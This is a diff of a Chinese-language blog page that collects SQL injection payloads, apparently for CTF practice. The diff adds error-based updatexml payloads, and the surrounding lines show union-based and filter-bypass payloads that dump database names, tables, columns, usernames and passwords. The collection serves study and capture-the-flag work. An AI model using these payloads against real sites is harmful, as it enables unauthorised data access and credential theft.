@@ -14,7 +14,7 @@
 <meta property="og:description" content="最近在做SQL相关题目，发现每次要输入臃肿的长句子，很耗精力，就准备将常用的代码等统计到一起。 正常的，没有相关过滤的：?id&#x3D;-1’    union select 1,2,group_concat(table_name) from information_schema.tables where table_schema&#x3D;database()     # 爆表 ?id&amp;#x3">
 <meta property="og:locale" content="zh_CN">
 <meta property="article:published_time" content="2026-12-30T11:48:20.000Z">
-<meta property="article:modified_time" content="2026-12-30T12:18:53.284Z">
+<meta property="article:modified_time" content="2026-12-30T13:46:04.833Z">
 <meta property="article:author" content="Toast145145">
 <meta name="twitter:card" content="summary">
   
@@ -108,6 +108,13 @@
 <p>爆列</p>
 <p>?id&#x3D;-1’     union select 1,2,group_concat(username,”~”,password) from users       #</p>
 <p>爆flag</p>
+<h2 id="正常的，没有相关过滤的报错注入"><a href="#正常的，没有相关过滤的报错注入" class="headerlink" title="正常的，没有相关过滤的报错注入"></a>正常的，没有相关过滤的报错注入</h2><p>？id&#x3D;1’ and updatexml(1,concat(0x7e, database()),3)#</p>
+<p>爆库</p>
+<p>?search&#x3D;1’    and updatexml(1,concat(0x7e, (select table_name from information_schema.tables where table_schema&#x3D;’库’)),3)    #</p>
+<p>爆表</p>
+<p>?search&#x3D;1‘   and updatexml(1,concat(0x7e, (select group_concat(column_name) from information_schema.columns where table_schema&#x3D;‘库’ and table_name&#x3D;‘表’)),3)   #</p>
+<p>爆列</p>
+<p>?search&#x3D;1’ and updatexml(1,concat(0x7e, (select group_concat(列) from users)),3)   #</p>
 <h2 id="对于空格，-，过滤的报错注入："><a href="#对于空格，-，过滤的报错注入：" class="headerlink" title="对于空格，&#x3D;，过滤的报错注入："></a>对于空格，&#x3D;，过滤的报错注入：</h2><p>所以1’   or(updatexml(1,concat(0x7e,database()),1),1)  #</p>
 <p>爆库</p>
 <p>所以1’  or(updatexml(1,concat(0x7e,(select(group_concat(table_name))from(information_schema.tables)where(table_schema)like”库”)),1),1)    #</p>
@@ -121,12 +128,12 @@
 <p>– 拿前半段 1’    or(updatexml(1,concat(0x7e,(select(group_concat(password))from(H4rDsq1))),1))     # – </p>
 <p>从第 26 位开始取后面剩下的（替换原来 right(password,25)）</p>
 <p> 1’     or(updatexml(1,concat(0x7e,(select(group_concat(substr(password,26))))from(H4rDsq1))),1))   #</p>
-<p>注意先加上‘#的URL编码，再进行复制</p>
+<p><strong>注意先加上‘#的URL编码，再进行复制</strong></p>
 
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/30/%E5%AF%B9%E4%BA%8ESQL%E6%B3%A8%E5%85%A5%E4%B8%AD%E7%9A%84%E5%B8%B8%E8%A7%81%E8%AF%AD%E5%8F%A5/" data-id="cmya3vica0011pgthcdz3569s" data-title="对于SQL注入中的常见语句" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/30/%E5%AF%B9%E4%BA%8ESQL%E6%B3%A8%E5%85%A5%E4%B8%AD%E7%9A%84%E5%B8%B8%E8%A7%81%E8%AF%AD%E5%8F%A5/" data-id="cmya6v0ft00104wthci9134py" data-title="对于SQL注入中的常见语句" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
